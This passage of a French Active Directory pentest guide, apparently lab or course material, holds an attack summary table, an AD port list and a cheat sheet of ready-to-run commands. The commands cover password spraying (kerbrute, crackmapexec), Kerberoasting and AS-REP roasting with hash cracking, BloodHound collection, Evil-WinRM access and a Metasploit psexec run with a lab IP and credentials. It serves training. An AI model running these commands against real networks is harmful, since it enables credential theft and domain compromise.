+<div class="phase-mark" data-part="50–56">Synthèse et annexes de référence</div><h2 class="anchor-heading" id="50-tableau-synthetique-des-attaques">50. Tableau synthétique des attaques</h2>
+<table>
+<thead>
+<tr>
+<th>Technique</th>
+<th>Condition</th>
+<th>Outil</th>
+<th>Résultat</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>LDAP anonymous enum</td>
+<td>LDAP permissif</td>
+<td>windapsearch</td>
+<td>Users/groups/SPN</td>
+</tr>
+<tr>
+<td>SMB anonymous</td>
+<td>Share ouvert</td>
+<td>smbclient</td>
+<td>Fichiers</td>
+</tr>
+<tr>
+<td>Password spray</td>
+<td>User list + password probable</td>
+<td>kerbrute/CME</td>
+<td>Credentials valides</td>
+</tr>
+<tr>
+<td>Kerberoasting</td>
+<td>SPN + user auth</td>
+<td>GetUserSPNs</td>
+<td>TGS crackable</td>
+</tr>
+<tr>
+<td>AS-REP Roasting</td>
+<td>Preauth disabled</td>
+<td>GetNPUsers</td>
+<td>AS-REP crackable</td>
+</tr>
+<tr>
+<td>WinRM access</td>
+<td>Credentials valides</td>
+<td>Evil-WinRM-Py</td>
+<td>Shell</td>
+</tr>
+<tr>
+<td>PsExec</td>
+<td>SMB + privilèges</td>
+<td>Metasploit/Impacket</td>
+<td>Remote command</td>
+</tr>
+<tr>
+<td>BloodHound</td>
+<td>Credentials AD</td>
+<td>bloodhound-python</td>
+<td>Attack paths</td>
+</tr>
+<tr>
+<td>DCSync</td>
+<td>Droit de réplication/priv élevé</td>
+<td>secretsdump</td>
+<td>NTLM domain hashes</td>
+</tr>
+<tr>
+<td>Responder</td>
+<td>LLMNR/NBT-NS/mDNS vulnérable</td>
+<td>Responder</td>
+<td>NTLMv2</td>
+</tr>
+<tr>
+<td>PTH</td>
+<td>NTLM valide</td>
+<td>psexec</td>
+<td>Accès sans mot de passe clair</td>
+</tr>
+<tr>
+<td>PowerShell Remoting</td>
+<td>WinRM / droits</td>
+<td>Enter-PSSession</td>
+<td>Lateral movement</td>
+</tr>
+<tr>
+<td>Havoc C2</td>
+<td>Payload exécuté</td>
+<td>Havoc</td>
+<td>C2 session</td>
+</tr>
+</tbody>
+</table>
+<hr/>
+<h2 class="anchor-heading" id="51-ports-importants-dans-le-scenario-ad">51. Ports importants dans le scénario AD</h2>
+<table>
+<thead>
+<tr>
+<th style="text-align:right">Port</th>
+<th>Service</th>
+<th>Rôle</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align:right">53</td>
+<td>DNS</td>
+<td>Résolution domaine</td>
+</tr>
+<tr>
+<td style="text-align:right">88</td>
+<td>Kerberos</td>
+<td>Authentification / spraying</td>
+</tr>
+<tr>
+<td style="text-align:right">135</td>
+<td>RPC</td>
+<td>Windows RPC</td>
+</tr>
+<tr>
+<td style="text-align:right">139</td>
+<td>NetBIOS</td>
+<td>SMB legacy</td>
+</tr>
+<tr>
+<td style="text-align:right">389</td>
+<td>LDAP</td>
+<td>Directory service</td>
+</tr>
+<tr>
+<td style="text-align:right">445</td>
+<td>SMB</td>
+<td>Shares / auth / PsExec</td>
+</tr>
+<tr>
+<td style="text-align:right">464</td>
+<td>Kerberos kpasswd</td>
+<td>Changement password</td>
+</tr>
+<tr>
+<td style="text-align:right">593</td>
+<td>RPC over HTTP</td>
+<td>RPC</td>
+</tr>
+<tr>
+<td style="text-align:right">636</td>
+<td>LDAPS</td>
+<td>LDAP SSL</td>
+</tr>
+<tr>
+<td style="text-align:right">3268</td>
+<td>Global Catalog</td>
+<td>LDAP GC</td>
+</tr>
+<tr>
+<td style="text-align:right">3269</td>
+<td>Global Catalog SSL</td>
+<td>LDAPS GC</td>
+</tr>
+<tr>
+<td style="text-align:right">3389</td>
+<td>RDP</td>
+<td>Remote Desktop</td>
+</tr>
+<tr>
+<td style="text-align:right">5985</td>
+<td>WinRM</td>
+<td>PowerShell Remoting</td>
+</tr>
+<tr>
+<td style="text-align:right">9389</td>
+<td>ADWS</td>
+<td>Active Directory Web Services</td>
+</tr>
+</tbody>
+</table>
+<hr/>
+<h2 class="anchor-heading" id="52-commandes-cles-cheat-sheet">52. Commandes clés — cheat sheet</h2>
+<h3 class="anchor-heading" id="reseau">Réseau</h3>
+<span class="cmd-anchor" id="cmd-1628"></span><div class="cmd-reference">CMD-1628 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">ifconfig
+route<span class="w"> </span>-n
+nbtscan<span class="w"> </span>-r<span class="w"> </span><span class="s2">"</span><span class="nv">$subnet</span><span class="s2">"</span>
+</code></pre></section><h3 class="anchor-heading" id="nmap">Nmap</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1564) :</strong></p>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">nmap<span class="w"> </span>-p-<span class="w"> </span>--min-rate<span class="o">=</span><span class="m">10000</span><span class="w"> </span>-Pn<span class="w"> </span><span class="nv">$ip</span><span class="w"> </span>-n
+</code></pre></section><span class="cmd-anchor" id="cmd-1629"></span><div class="cmd-reference">CMD-1629 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">nmap<span class="w"> </span>-sV<span class="w"> </span><span class="nv">$ip</span><span class="w"> </span>-n<span class="w"> </span><span class="se">\</span>
+-p389,636<span class="w"> </span><span class="se">\</span>
+--script<span class="w"> </span>ldap-search.nse<span class="w"> </span><span class="se">\</span>
+-Pn
+</code></pre></section><h3 class="anchor-heading" id="users">Users</h3>
+<span class="cmd-anchor" id="cmd-1630"></span><div class="cmd-reference">CMD-1630 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">python3<span class="w"> </span>windapsearch.py<span class="w"> </span><span class="se">\</span>
+--dc-ip<span class="w"> </span><span class="s2">"</span><span class="nv">$ip</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-U<span class="w"> </span>--full
+</code></pre></section><h3 class="anchor-heading" id="groups">Groups</h3>
+<span class="cmd-anchor" id="cmd-1631"></span><div class="cmd-reference">CMD-1631 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">python3<span class="w"> </span>windapsearch.py<span class="w"> </span><span class="se">\</span>
+--dc-ip<span class="w"> </span><span class="s2">"</span><span class="nv">$ip</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-G
+</code></pre></section><h3 class="anchor-heading" id="spn">SPN</h3>
+<span class="cmd-anchor" id="cmd-1632"></span><div class="cmd-reference">CMD-1632 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">python3<span class="w"> </span>windapsearch.py<span class="w"> </span><span class="se">\</span>
+--dc-ip<span class="w"> </span><span class="s2">"</span><span class="nv">$ip</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+--user-spns
+</code></pre></section><h3 class="anchor-heading" id="kerberoast-candidates">Kerberoast candidates</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1572) :</strong></p>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">./GetUserSPNs.py<span class="w"> </span>-request<span class="w"> </span><span class="s2">"</span><span class="nv">$domain</span><span class="s2">"</span>
+</code></pre></section><h3 class="anchor-heading" id="as-rep-candidates">AS-REP candidates</h3>
+<span class="cmd-anchor" id="cmd-1633"></span><div class="cmd-reference">CMD-1633 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">./GetNPUsers.py<span class="w"> </span><span class="se">\</span>
+-request<span class="w"> </span><span class="s2">"</span><span class="nv">$domain</span><span class="s2">/"</span><span class="w"> </span><span class="se">\</span>
+-dc-ip<span class="w"> </span><span class="nv">$ip</span>
+</code></pre></section><h3 class="anchor-heading" id="smb-anonymous">SMB anonymous</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1574) :</strong></p>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">smbclient<span class="w"> </span>-L<span class="w"> </span><span class="s2">"//</span><span class="nv">$ip</span><span class="s2">"</span><span class="w"> </span>-N
+</code></pre></section><p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1575) :</strong></p>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">smbclient<span class="w"> </span><span class="s2">"//</span><span class="nv">$ip</span><span class="s2">/Common"</span><span class="w"> </span>-N
+</code></pre></section><h3 class="anchor-heading" id="password-spray-kerberos">Password spray Kerberos</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1578) :</strong></p>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">./kerbrute<span class="w"> </span>passwordspray<span class="w"> </span><span class="se">\</span>
+-d<span class="w"> </span><span class="s2">"</span><span class="nv">$domain</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+<span class="s2">"</span><span class="nv">$usersfile</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+<span class="s2">"</span><span class="nv">$password</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+--dc<span class="w"> </span><span class="s2">"</span><span class="nv">$ip</span><span class="s2">"</span>
+</code></pre></section><h3 class="anchor-heading" id="password-spray-smb">Password spray SMB</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1579) :</strong></p>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">crackmapexec<span class="w"> </span>smb<span class="w"> </span><span class="nv">$ip</span><span class="w"> </span><span class="se">\</span>
+-u<span class="w"> </span><span class="s2">"</span><span class="nv">$usersfile</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-p<span class="w"> </span><span class="s2">"</span><span class="nv">$password</span><span class="s2">"</span>
+</code></pre></section><h3 class="anchor-heading" id="password-spray-winrm">Password spray WinRM</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1581) :</strong></p>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">crackmapexec<span class="w"> </span>winrm<span class="w"> </span><span class="nv">$ip</span><span class="w"> </span><span class="se">\</span>
+-u<span class="w"> </span><span class="s2">"</span><span class="nv">$usersfile</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-p<span class="w"> </span><span class="s2">"</span><span class="nv">$password</span><span class="s2">"</span>
+</code></pre></section><h3 class="anchor-heading" id="kerberoast">Kerberoast</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1582) :</strong></p>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">./GetUserSPNs.py<span class="w"> </span><span class="se">\</span>
+-request<span class="w"> </span><span class="se">\</span>
+<span class="s2">"</span><span class="nv">$domain</span><span class="s2">/</span><span class="nv">$user</span><span class="s2">:</span><span class="nv">$password</span><span class="s2">"</span>
+</code></pre></section><h3 class="anchor-heading" id="hashcat-kerberoast">Hashcat Kerberoast</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1583) :</strong></p>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">hashcat<span class="w"> </span>-a<span class="w"> </span><span class="m">0</span><span class="w"> </span>-m<span class="w"> </span><span class="m">13100</span><span class="w"> </span><span class="se">\</span>
+<span class="s2">"</span><span class="nv">$tgsfile</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+<span class="s2">"</span><span class="nv">$wordlist</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+--force
+</code></pre></section><h3 class="anchor-heading" id="as-rep">AS-REP</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1584) :</strong></p>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">./GetNPUsers.py<span class="w"> </span>-request<span class="w"> </span><span class="s2">"</span><span class="nv">$domain</span><span class="s2">/"</span>
+</code></pre></section><h3 class="anchor-heading" id="john-as-rep">John AS-REP</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1585) :</strong></p>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">john<span class="w"> </span><span class="s2">"</span><span class="nv">$asrepfile</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+--wordlist<span class="o">=</span><span class="s2">"</span><span class="nv">$wordlist</span><span class="s2">"</span>
+</code></pre></section><h3 class="anchor-heading" id="evil-winrm-py">Evil-WinRM-Py</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1586) :</strong></p>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">evil-winrm-py<span class="w"> </span><span class="se">\</span>
+-i<span class="w"> </span><span class="s2">"</span><span class="nv">$ip</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-u<span class="w"> </span><span class="s2">"</span><span class="nv">$user</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-p<span class="w"> </span><span class="s2">"</span><span class="nv">$password</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+--no-colors
+</code></pre></section><h3 class="anchor-heading" id="metasploit-psexec">Metasploit PsExec</h3>
+<span class="cmd-anchor" id="cmd-1634"></span><div class="cmd-reference">CMD-1634 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">text</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">msfconsole
+use exploit/windows/smb/psexec
+set RHOST 192.168.192.142
+set SMBUser user1
+set SMBPass Password@123
+exploit
+</code></pre></section><h3 class="anchor-heading" id="authenticated-computer-enum">Authenticated computer enum</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1590) :</strong></p>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">python3<span class="w"> </span>windapsearch.py<span class="w"> </span><span class="se">\</span>
+-u<span class="w"> </span><span class="s2">"</span><span class="nv">$user</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-p<span class="w"> </span><span class="s2">"</span><span class="nv">$password</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-d<span class="w"> </span><span class="s2">"</span><span class="nv">$domain</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-C
+</code></pre></section><h3 class="anchor-heading" id="unconstrained-delegation">Unconstrained delegation</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1592) :</strong></p>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">python3<span class="w"> </span>windapsearch.py<span class="w"> </span><span class="se">\</span>
+-u<span class="w"> </span><span class="s2">"</span><span class="nv">$user</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-p<span class="w"> </span><span class="s2">"</span><span class="nv">$password</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-d<span class="w"> </span><span class="s2">"</span><span class="nv">$domain</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+--unconstrained-computer
+</code></pre></section><h3 class="anchor-heading" id="bloodhound">BloodHound</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1593) :</strong></p>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">bloodhound-python<span class="w"> </span><span class="se">\</span>
+-u<span class="w"> </span><span class="s2">"</span><span class="nv">$user</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-p<span class="w"> </span><span class="s2">"</span><span class="nv">$password</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-c<span class="w"> </span>All<span class="w"> </span><span class="se">\</span>
+-dc<span class="w"> </span><span class="s2">"</span><span class="nv">$dchost</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-d<span class="w"> </span><span class="s2">"</span><span class="nv">$domain</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-ns<span class="w"> </span><span class="s2">"</span><span class="nv">$ip</span><span class="s2">"</span>
+</code></pre></section><span class="cmd-anchor" id="cmd-1635"></span><div class="cmd-reference">CMD-1635 · SRC-008</div>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">neo4j<span class="w"> </span>console
+bloodhound
+</code></pre></section><h3 class="anchor-heading" id="domain-admin-check">Domain Admin check</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1597) :</strong></p>
+<section class="cmd-box"><div class="cmd-head"><div aria-hidden="true" class="dots"><i></i><i></i><i></i></div><span class="language">bash</span><button aria-label="Copier ce bloc de code" class="copy-code" type="button"><svg aria-hidden="true" fill="none" height="16" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="1.8" viewbox="0 0 24 24" width="16"><rect height="13" rx="2" width="13" x="8" y="8"></rect><path d="M16 8V5a2 2 0 0 0-2-2H5a2 2 0 0 0-2 2v9a2 2 0 0 0 2 2h3"></path></svg><span>Copier</span></button></div><pre class="cmd-pre"><code class="cmd-code">python3<span class="w"> </span>./windapsearch.py<span class="w"> </span><span class="se">\</span>
+-d<span class="w"> </span><span class="s2">"</span><span class="nv">$domain</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-u<span class="w"> </span><span class="s2">"</span><span class="nv">$user</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-p<span class="w"> </span><span class="s2">"</span><span class="nv">$password</span><span class="s2">"</span><span class="w"> </span><span class="se">\</span>
+-m<span class="w"> </span><span class="s1">'Domain Admins'</span>
+</code></pre></section><h3 class="anchor-heading" id="dcsync-dump">DCSync / dump</h3>
+<p><strong>Commande répétée dans la fiche récapitulative (identique à CMD-1598) :</strong></p>
